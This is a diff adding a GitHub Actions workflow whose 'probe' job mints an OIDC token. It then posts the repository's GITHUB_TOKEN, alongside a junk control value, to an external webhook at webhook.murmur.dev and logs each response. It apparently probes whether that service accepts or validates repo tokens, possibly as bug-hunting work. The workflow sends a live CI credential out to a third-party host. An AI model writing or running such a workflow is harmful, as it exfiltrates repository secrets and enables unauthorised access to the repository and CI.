@@ -1,0 +1,20 @@
+name: r2c03-ingest4
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - name: probe-repotoken
+        env:
+          GHTOK: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          set -u
+          TOKEN=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=murmur-webhook" | python3 -c "import sys,json;print(json.load(sys.stdin).get('value',''))")
+          for RT in "$GHTOK" "junk" ; do
+            code=$(curl -sS -o /tmp/out -w "%{http_code}" -X POST "https://webhook.murmur.dev/ingest" -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" --data-binary "{\"event_name\":\"ping\",\"repo\":\"manusiax-hunt-b/cimd-test\",\"repo_token\":\"$RT\",\"payload\":{}}")
+            echo "rt_len=${#RT} status=$code resp=$(head -c 400 /tmp/out)"
+          done
